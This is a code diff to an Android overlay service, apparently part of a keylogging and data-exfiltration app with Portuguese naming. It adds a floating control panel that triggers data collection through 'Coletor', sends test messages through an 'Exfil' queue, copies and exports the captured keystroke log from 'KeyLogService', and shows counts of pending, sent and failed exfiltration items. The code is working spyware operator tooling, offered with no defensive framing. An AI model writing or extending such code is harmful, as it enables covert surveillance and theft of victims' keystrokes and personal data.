@@ -9,8 +9,11 @@ import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.graphics.Color;
+import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
+import android.net.Uri;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
@@ -23,16 +26,30 @@ import android.widget.Button;
 import android.widget.LinearLayout;
 import android.widget.ScrollView;
 import android.widget.TextView;
+import android.widget.Toast;
+
+import java.io.File;
+import java.io.FileOutputStream;
+import java.nio.charset.StandardCharsets;
 
 public class OverlayService extends Service {
 
+    public static volatile boolean ATIVO;
+
+    private static final int ACENTO = 0xFF00E0A0;
+    private static final int VERMELHO = 0xFFFF5252;
+    private static final int AMARELO = 0xFFFFC107;
+    private static final int FUNDO = 0xF2080A0B;
+
     private WindowManager wm;
-    private View bolha;
+    private TextView bolha;
     private LinearLayout painel;
-    private TextView console;
-    private final Handler h = new Handler(Looper.getMainLooper());
+    private TextView console, status;
     private WindowManager.LayoutParams pBolha, pPainel;
-    private boolean rodando = true;
+    private final Handler h = new Handler(Looper.getMainLooper());
+    private boolean vivo = true;
+    private boolean expandido;
+    private SharedPreferences prefs;
 
     @Override
     public IBinder onBind(Intent i) { return null; }
@@ -40,20 +57,23 @@ public class OverlayService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
+        ATIVO = true;
         Alvo.setCtx(this);
+        prefs = getSharedPreferences("fluxo", Context.MODE_PRIVATE);
         canal();
         if (Build.VERSION.SDK_INT >= 26) startForeground(1, notificacao());
         else startForeground(1, new Notification());
         wm = (WindowManager) getSystemService(WINDOW_SERVICE);
         try { montar(); } catch (Throwable ignored) { }
-        h.postDelayed(atualizar, 1500);
+        h.postDelayed(atualizar, 800);
     }
 
     private void canal() {
         if (Build.VERSION.SDK_INT < 26) return;
         NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
         if (nm == null) return;
-        NotificationChannel ch = new NotificationChannel("venice", "Coletor", NotificationManager.IMPORTANCE_MIN);
+        NotificationChannel ch = new NotificationChannel("venice", "Coletor", NotificationManager.IMPORTANCE_LOW);
+        ch.setShowBadge(false);
         nm.createNotificationChannel(ch);
     }
 
@@ -64,9 +84,10 @@ public class OverlayService extends Service {
                 ? new Notification.Builder(this, "venice")
                 : new Notification.Builder(this);
         return b.setContentTitle("Coletor ativo")
-                .setContentText("toque para abrir")
+                .setContentText("fila: " + Exfil.pendentes())
                 .setSmallIcon(android.R.drawable.ic_menu_view)
                 .setContentIntent(pi)
+                .setOnlyAlertOnce(true)
                 .setOngoing(true)
                 .build();
     }
@@ -77,47 +98,50 @@ public class OverlayService extends Service {
                 : WindowManager.LayoutParams.TYPE_PHONE;
 
         pBolha = new WindowManager.LayoutParams(
-                WindowManager.LayoutParams.WRAP_CONTENT, WindowManager.LayoutParams.WRAP_CONTENT,
-                tipo,
+                dp(46), dp(46), tipo,
                 WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE | WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS,
                 android.graphics.PixelFormat.TRANSLUCENT);
         pBolha.gravity = Gravity.TOP | Gravity.START;
-        pBolha.x = 20;
-        pBolha.y = 220;
+        pBolha.x = prefs.getInt("bolha_x", dp(12));
+        pBolha.y = prefs.getInt("bolha_y", dp(200));
 
         GradientDrawable bg = new GradientDrawable();
         bg.setShape(GradientDrawable.OVAL);
-        bg.setColor(Color.parseColor("#CC111111"));
-        bg.setStroke(2, Color.parseColor("#00E0A0"));
+        bg.setColor(0xE0101314);
+        bg.setStroke(dp(2), ACENTO);
 
-        TextView tv = new TextView(this);
-        tv.setText("V");
-        tv.setTextColor(Color.parseColor("#00E0A0"));
-        tv.setTextSize(18);
-        tv.setGravity(Gravity.CENTER);
-        tv.setTypeface(null, android.graphics.Typeface.BOLD);
-        tv.setBackground(bg);
-        bolha = tv;
+        bolha = new TextView(this);
+        bolha.setText("V");
+        bolha.setTextColor(ACENTO);
+        bolha.setTextSize(17);
+        bolha.setGravity(Gravity.CENTER);
+        bolha.setTypeface(null, Typeface.BOLD);
+        bolha.setBackground(bg);
 
-        tv.setOnTouchListener(new View.OnTouchListener() {
+        bolha.setOnTouchListener(new View.OnTouchListener() {
             int x0, y0;
             float tX, tY;
             boolean arrastou;
 
             @Override
             public boolean onTouch(View v, MotionEvent e) {
-                switch (e.getAction()) {
+                switch (e.getActionMasked()) {
                     case MotionEvent.ACTION_DOWN:
-                        x0 = pBolha.x; y0 = pBolha.y; tX = e.getRawX(); tY = e.getRawY(); arrastou = false;
+                        x0 = pBolha.x; y0 = pBolha.y;
+                        tX = e.getRawX(); tY = e.getRawY();
+                        arrastou = false;
                         return true;
-                    case MotionEvent.ACTION_MOVE:
+                    case MotionEvent.ACTION_MOVE: {
                         int dx = (int) (e.getRawX() - tX), dy = (int) (e.getRawY() - tY);
-                        if (Math.abs(dx) > 8 || Math.abs(dy) > 8) arrastou = true;
-                        pBolha.x = x0 + dx; pBolha.y = y0 + dy;
+                        if (Math.abs(dx) > dp(6) || Math.abs(dy) > dp(6)) arrastou = true;
+                        pBolha.x = Math.max(0, x0 + dx);
+                        pBolha.y = Math.max(0, y0 + dy);
                         try { wm.updateViewLayout(bolha, pBolha); } catch (Throwable ignored) { }
                         return true;
+                    }
                     case MotionEvent.ACTION_UP:
                         if (!arrastou) alternar();
+                        else encaixar();
                         return true;
                 }
                 return false;
@@ -127,71 +151,135 @@ public class OverlayService extends Service {
         wm.addView(bolha, pBolha);
 
         pPainel = new WindowManager.LayoutParams(
-                WindowManager.LayoutParams.MATCH_PARENT, 760, tipo,
+                WindowManager.LayoutParams.MATCH_PARENT, dp(380), tipo,
                 WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL,
                 android.graphics.PixelFormat.TRANSLUCENT);
         pPainel.gravity = Gravity.BOTTOM;
-        pPainel.y = 40;
-        pPainel.x = 20;
-        pPainel.width = WindowManager.LayoutParams.MATCH_PARENT - 60;
+        pPainel.y = dp(30);
+        pPainel.x = dp(10);
+        pPainel.width = WindowManager.LayoutParams.MATCH_PARENT - dp(20);
 
         painel = new LinearLayout(this);
         painel.setOrientation(LinearLayout.VERTICAL);
         GradientDrawable fundo = new GradientDrawable();
-        fundo.setCornerRadius(28);
-        fundo.setColor(Color.parseColor("#F00A0A0A"));
-        fundo.setStroke(2, Color.parseColor("#00E0A0"));
+        fundo.setCornerRadius(dp(20));
+        fundo.setColor(FUNDO);
+        fundo.setStroke(dp(2), ACENTO);
         painel.setBackground(fundo);
-        painel.setPadding(22, 22, 22, 22);
+        painel.setPadding(dp(14), dp(12), dp(14), dp(12));
         painel.setVisibility(View.GONE);
 
-        LinearLayout barra = new LinearLayout(this);
-        barra.setOrientation(LinearLayout.HORIZONTAL);
+        LinearLayout topo = new LinearLayout(this);
+        topo.setOrientation(LinearLayout.HORIZONTAL);
+        topo.setGravity(Gravity.CENTER_VERTICAL);
 
-        barra.addView(botao("ENVIAR TUDO", () -> {
-            Coletor.tudo();
-            escrever("> coleta disparada");
+        status = new TextView(this);
+        status.setText("fila 0 · enviados 0 · mortos 0");
+        status.setTextColor(AMARELO);
+        status.setTextSize(9.5f);
+        status.setTypeface(Typeface.MONOSPACE);
+        LinearLayout.LayoutParams lps = new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+        topo.addView(status, lps);
+
+        topo.addView(mini("+", () -> {
+            expandido = !expandido;
+            pPainel.height = dp(expandido ? 560 : 380);
+            try { wm.updateViewLayout(painel, pPainel); } catch (Throwable ignored) { }
         }));
-        barra.addView(botao("COPIAR", () -> {
+        topo.addView(mini("X", this::alternar));
+        painel.addView(topo);
+
+        LinearLayout l1 = new LinearLayout(this);
+        l1.setOrientation(LinearLayout.HORIZONTAL);
+        l1.setPadding(0, dp(8), 0, 0);
+        l1.addView(botao("COLETAR", () -> { Coletor.tudo(); escrever("> coleta"); }));
+        l1.addView(botao("TESTAR", () -> {
+            Exfil.urgente("TESTE", "overlay em " + Build.MODEL);
+            escrever("> teste urgente");
+        }));
+        l1.addView(botao("COPIAR", () -> {
             KeyLogService s = KeyLogService.obter();
             String t = s == null ? "" : s.getLog();
             ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
             if (cm != null) cm.setPrimaryClip(ClipData.newPlainText("log", t));
-            escrever("> log copiado (" + t.length() + ")");
+            escrever("> copiado " + t.length());
         }));
-        barra.addView(botao("LIMPAR", () -> {
+        l1.addView(botao("LIMPAR", () -> {
             KeyLogService s = KeyLogService.obter();
             if (s != null) s.limpar();
             console.setText("");
         }));
-        painel.addView(barra);
+        painel.addView(l1);
+
+        LinearLayout l2 = new LinearLayout(this);
+        l2.setOrientation(LinearLayout.HORIZONTAL);
+        l2.setPadding(0, dp(6), 0, 0);
+        l2.addView(botao("EXPORTAR", this::exportar));
+        l2.addView(botao("FILA 0", () -> {
+            Exfil.limparFila();
+            escrever("> fila zerada");
+        }));
+        l2.addView(botao("PARAR", () -> stopService(new Intent(this, OverlayService.class))));
+        painel.addView(l2);
 
         ScrollView sc = new ScrollView(this);
         console = new TextView(this);
-        console.setTextColor(Color.parseColor("#DDDDDD"));
-        console.setTextSize(10);
-        console.setTypeface(android.graphics.Typeface.MONOSPACE);
+        console.setTextColor(0xFFC6D2D4);
+        console.setTextSize(9.5f);
+        console.setTypeface(Typeface.MONOSPACE);
         console.setText("aguardando...\n");
         sc.addView(console);
         LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
                 LinearLayout.LayoutParams.MATCH_PARENT, 0, 1f);
-        lp.topMargin = 14;
+        lp.topMargin = dp(8);
         painel.addView(sc, lp);
+    }
+
+    private TextView mini(String rotulo, Runnable acao) {
+        TextView t = new TextView(this);
+        t.setText(rotulo);
+        t.setTextColor(ACENTO);
+        t.setTextSize(13);
+        t.setGravity(Gravity.CENTER);
+        GradientDrawable bg = new GradientDrawable();
+        bg.setColor(0xFF141A1C);
+        bg.setCornerRadius(dp(7));
+        t.setBackground(bg);
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(dp(30), dp(26));
+        lp.leftMargin = dp(6);
+        t.setLayoutParams(lp);
+        t.setOnClickListener(v -> { try { acao.run(); } catch (Throwable ignored) { } });
+        return t;
     }
 
     private Button botao(String rotulo, Runnable acao) {
         Button b = new Button(this);
         b.setText(rotulo);
-        b.setTextSize(9);
-        b.setTextColor(Color.parseColor("#00E0A0"));
-        b.setBackgroundColor(Color.parseColor("#151515"));
-        b.setPadding(6, 6, 6, 6);
+        b.setTextSize(8.5f);
+        b.setAllCaps(true);
+        b.setTextColor(ACENTO);
+        GradientDrawable bg = new GradientDrawable();
+        bg.setColor(0xFF141A1C);
+        bg.setCornerRadius(dp(8));
+        bg.setStroke(1, 0xFF233033);
+        b.setBackground(bg);
+        b.setMinHeight(0);
+        b.setMinimumHeight(0);
+        b.setPadding(dp(4), dp(4), dp(4), dp(4));
         LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(0,
                 LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
-        lp.rightMargin = 8;
+        lp.rightMargin = dp(5);
         b.setLayoutParams(lp);
         b.setOnClickListener(v -> { try { acao.run(); } catch (Throwable ignored) { } });
         return b;
+    }
+
+    private void encaixar() {
+        int largura = getResources().getDisplayMetrics().widthPixels;
+        pBolha.x = pBolha.x + dp(46) / 2 > largura / 2 ? largura - dp(52) : dp(6);
+        try { wm.updateViewLayout(bolha, pBolha); } catch (Throwable ignored) { }
+        prefs.edit().putInt("bolha_x", pBolha.x).putInt("bolha_y", pBolha.y).apply();
     }
 
     private void alternar() {
@@ -199,36 +287,61 @@ public class OverlayService extends Service {
         try {
             if (painel.getParent() == null) {
                 wm.addView(painel, pPainel);
-                painel.setVisibility(View.VISIBLE);
             } else {
                 painel.setVisibility(painel.getVisibility() == View.VISIBLE ? View.GONE : View.VISIBLE);
             }
         } catch (Throwable ignored) { }
     }
 
-    private void escrever(String t) {
-        if (console != null) console.append(t + "\n");
+    private void escrever(String t) { if (console != null) console.append(t + "\n"); }
+
+    private void exportar() {
+        try {
+            KeyLogService s = KeyLogService.obter();
+            String log = s == null ? "" : s.getLog();
+            File f = new File(getExternalFilesDir(null), "ov_" + System.currentTimeMillis() + ".txt");
+            try (FileOutputStream o = new FileOutputStream(f)) {
+                o.write(log.getBytes(StandardCharsets.UTF_8));
+            }
+            Intent i = new Intent(Intent.ACTION_SEND);
+            i.setType("text/plain");
+            i.putExtra(Intent.EXTRA_STREAM, Uri.fromFile(f));
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(Intent.createChooser(i, "exportar"));
+        } catch (Throwable t) {
+            Toast.makeText(this, "falha: " + t.getMessage(), Toast.LENGTH_SHORT).show();
+        }
     }
 
     private final Runnable atualizar = new Runnable() {
         @Override
         public void run() {
-            if (!rodando) return;
+            if (!vivo) return;
             try {
+                int fila = Exfil.pendentes();
+                if (status != null) {
+                    status.setText("fila " + fila + " · env " + Exfil.enviados() + " · mortos " + Exfil.mortos());
+                    status.setTextColor(fila > 20 ? VERMELHO : fila > 0 ? AMARELO : ACENTO);
+                }
                 KeyLogService s = KeyLogService.obter();
                 if (s != null && console != null) {
                     String log = s.getLog();
-                    if (!log.isEmpty()) console.setText(log.length() > 6000 ? log.substring(log.length() - 6000) : log);
+                    if (!log.isEmpty()) {
+                        String v = log.length() > 7000 ? log.substring(log.length() - 7000) : log;
+                        if (!v.contentEquals(console.getText())) console.setText(v);
+                    }
                 }
-                escrever("fila: " + Exfil.pendentes());
             } catch (Throwable ignored) { }
-            h.postDelayed(this, 3000);
+            h.postDelayed(this, 1800);
         }
     };
 
+    private int dp(int v) { return (int) (v * getResources().getDisplayMetrics().density); }
+
     @Override
     public void onDestroy() {
-        rodando = false;
+        vivo = false;
+        ATIVO = false;
         h.removeCallbacks(atualizar);
         try { if (painel != null && painel.getParent() != null) wm.removeView(painel); } catch (Throwable ignored) { }
         try { if (bolha != null && bolha.getParent() != null) wm.removeView(bolha); } catch (Throwable ignored) { }
